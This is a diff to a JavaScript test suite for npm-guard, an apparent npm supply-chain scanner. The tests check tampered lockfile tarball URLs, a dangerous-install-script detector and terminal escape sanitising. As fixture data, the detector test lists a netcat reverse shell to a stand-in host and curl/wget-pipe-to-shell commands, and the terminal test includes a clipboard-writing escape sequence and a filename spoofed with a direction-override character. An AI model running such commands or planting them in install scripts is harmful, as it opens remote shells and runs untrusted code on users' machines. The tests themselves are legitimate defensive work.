@@ -10,9 +10,9 @@ import { analyzeFile } from "../dist/analyzer.js";
 import { addAllow, isAllowed, loadConfig } from "../dist/config.js";
 import { fetchRetry } from "../dist/http.js";
 import { parseLockfile } from "../dist/lockfile.js";
-import { renderMarkdown } from "../dist/report.js";
+import { c, renderMarkdown, terminalSafe } from "../dist/report.js";
 import { classify, scanLockfile } from "../dist/scan-lock.js";
-import { TAMPER_SIGNALS, NEVER_BASELINE, signalPoints } from "../dist/score.js";
+import { dangerousInstallScript, lockUrlMismatch, NEVER_BASELINE, signalPoints, TAMPER_SIGNALS } from "../dist/score.js";
 import { LIMITS, summarize } from "../dist/summary.js";
 import { installFakeRegistry, lockEntry } from "./_helpers.mjs";
 
@@ -201,7 +201,7 @@ test("comentário de PR pequeno: sem a linha de cortados", () => {
 });
 
 test("sinais de adulteração: existem na tabela, nunca vão para o baseline", () => {
-  assert.deepEqual([...TAMPER_SIGNALS].sort(), ["integrity-mismatch", "lock-mismatch"]);
+  assert.deepEqual([...TAMPER_SIGNALS].sort(), ["integrity-mismatch", "lock-mismatch", "lock-url-mismatch"]);
   for (const id of TAMPER_SIGNALS) {
     assert.ok(signalPoints(id) !== undefined, id);
     assert.ok(NEVER_BASELINE.includes(id), id);
@@ -258,4 +258,95 @@ test("arquivo não parseável: as ocorrências achadas no texto trazem a linha",
   assert.equal(line("child_process"), 4);
   assert.equal(line("network"), 5);
   assert.equal(line("env-bulk"), 5);
+});
+
+// ---------------------------------------------------------------------------------------------- URL do lockfile
+
+
+test("URL do lockfile: o tarball publicado (inclusive pelo espelho do yarn e com escopo codificado) não acusa", () => {
+  const pub = "https://registry.npmjs.org/@babel/core/-/core-7.0.0.tgz";
+  assert.equal(lockUrlMismatch(pub, pub), false);
+  assert.equal(lockUrlMismatch("https://registry.yarnpkg.com/@babel/core/-/core-7.0.0.tgz#abc123", pub), false);
+  assert.equal(lockUrlMismatch("https://registry.npmjs.org/@babel%2fcore/-/core-7.0.0.tgz", pub), false);
+  assert.equal(lockUrlMismatch(undefined, pub), false, "pnpm e yarn 2+ não guardam URL");
+});
+
+test("URL do lockfile: tarball de outro pacote ou de outra versão acusa", () => {
+  const pub = "https://registry.npmjs.org/lodash/-/lodash-4.17.21.tgz";
+  for (const url of [
+    "https://registry.npmjs.org/evilpkg/-/evilpkg-1.0.0.tgz",
+    "https://registry.npmjs.org/lodash/-/lodash-4.17.20.tgz",
+    "https://registry.npmjs.org/lodash/-/lodash-4.17.21.tgz/../../evilpkg/-/evilpkg-1.0.0.tgz",
+    "http://registry.npmjs.org/lodash/-/lodash-4.17.21.tgz",
+    "https://registry.npmjs.org:8443/lodash/-/lodash-4.17.21.tgz",
+    "nem uma URL",
+  ]) assert.equal(lockUrlMismatch(url, pub), true, url);
+});
+
+test("scan: lockfile que aponta o pacote para o tarball de outro (sem integrity) dá ALTO e a allowlist não silencia", async () => {
+  const reg = installFakeRegistry({
+    lodash: { "4.17.21": { files: { "index.js": "module.exports = 1;" } } },
+    evilpkg: { "1.0.0": { files: { "index.js": "module.exports = 2;" } } },
+  });
+  try {
+    const dir = tmp();
+    const file = join(dir, "package-lock.json");
+    writeFileSync(file, JSON.stringify({ lockfileVersion: 3, packages: { "": {},
+      "node_modules/lodash": { version: "4.17.21", resolved: "https://registry.npmjs.org/evilpkg/-/evilpkg-1.0.0.tgz" } } }));
+    addAllow(dir, [{ name: "lodash", version: "4.17.21" }]);
+    const [e] = (await scanLockfile(file, { concurrency: 1, useCache: false, prodOnly: false })).entries;
+    assert.equal(e.report.level, "ALTO");
+    assert.ok(e.report.signals.some((s) => s.id === "lock-url-mismatch"));
+    assert.equal(e.allowed, false);
+  } finally {
+    reg.restore();
+  }
+});
+
+test("yarn.lock: a URL também é conferida", async () => {
+  const reg = installFakeRegistry({ lodash: { "4.17.21": { files: { "index.js": "1" } } }, evilpkg: { "4.17.21": { files: { "index.js": "2" } } } });
+  try {
+    const dir = tmp();
+    const file = join(dir, "yarn.lock");
+    // O nome vem da URL: lodash vira evilpkg@4.17.21, cuja URL publicada é outra (evilpkg-4.17.21.tgz).
+    writeFileSync(file, '# yarn lockfile v1\n\nlodash@^4.17.21:\n  version "4.17.21"\n  resolved "https://registry.yarnpkg.com/evilpkg/-/evilpkg-1.0.0.tgz"\n');
+    const [e] = (await scanLockfile(file, { concurrency: 1, useCache: false, prodOnly: false })).entries;
+    assert.ok(e.report.signals.some((s) => s.id === "lock-url-mismatch"));
+  } finally {
+    reg.restore();
+  }
+});
+
+// ---------------------------------------------------------------------------------------------- scripts de instalação
+
+test("script de instalação: rsync, sync e func não são netcat", () => {
+  for (const s of ["rsync -a assets dist", "npm run sync && echo done", "func build"]) assert.equal(dangerousInstallScript(s), false, s);
+  for (const s of ["nc -e /bin/sh collector.invalid 4444", "cat x | nc collector.invalid 1", "curl -s x | sh", "wget -qO- x|bash"]) assert.equal(dangerousInstallScript(s), true, s);
+});
+
+// ---------------------------------------------------------------------------------------------- terminal
+
+test("terminal: sequências de controle vindas de fora viram texto; as cores do npm-guard ficam", () => {
+  const out = terminalSafe(`\x1b[31mALTO\x1b[0m curl x|sh \x1b[2K\x1b[1A\x1b]52;c;ZWNobw==\x07 \u202egnp.exe`);
+  assert.ok(out.startsWith("\x1b[31mALTO\x1b[0m"));
+  assert.ok(!/\x1b\[2K|\x1b\[1A|\x1b\]|\x07|\u202e/.test(out));
+  assert.match(out, /\\x1b\[2K\\x1b\[1A\\x1b\]52;c;ZWNobw==\\x07 \\u202egnp\.exe/);
+});
+
+test("terminal: NO_COLOR e saída redirecionada desligam as cores; FORCE_COLOR liga", () => {
+  const saved = { NO_COLOR: process.env.NO_COLOR, FORCE_COLOR: process.env.FORCE_COLOR, GITHUB_ACTIONS: process.env.GITHUB_ACTIONS };
+  try {
+    delete process.env.GITHUB_ACTIONS;
+    delete process.env.FORCE_COLOR;
+    process.env.NO_COLOR = "1";
+    assert.equal(c.red("x"), "x");
+    delete process.env.NO_COLOR;
+    if (!process.stdout.isTTY) assert.equal(c.red("x"), "x", "saída que não é terminal");
+    process.env.FORCE_COLOR = "1";
+    assert.equal(c.red("x"), "\x1b[31mx\x1b[0m");
+    process.env.FORCE_COLOR = "0";
+    assert.equal(c.red("x"), "x");
+  } finally {
+    for (const [k, v] of Object.entries(saved)) if (v === undefined) delete process.env[k]; else process.env[k] = v;
+  }
 });
